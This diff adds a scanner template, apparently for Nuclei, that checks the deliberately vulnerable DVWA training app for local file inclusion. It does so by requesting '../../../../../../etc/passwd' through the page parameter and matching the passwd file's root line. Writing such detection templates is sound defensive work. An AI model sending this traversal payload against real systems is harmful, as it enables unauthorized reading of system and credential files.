@@ -1,0 +1,21 @@
+id: dvwa-file-inclusion
+info:
+  name: DVWA Local File Inclusion (LFI)
+  author: sec-agi
+  severity: high
+  description: Detects directory traversal and local file inclusion on DVWA page parameter
+  tags: lfi,dast,dvwa
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/vulnerabilities/fi/?page=../../../../../../etc/passwd"
+    matchers-condition: and
+    matchers:
+      - type: regex
+        regex:
+          - "root:.*:0:0:"
+        part: body
+      - type: status
+        status:
+          - 200
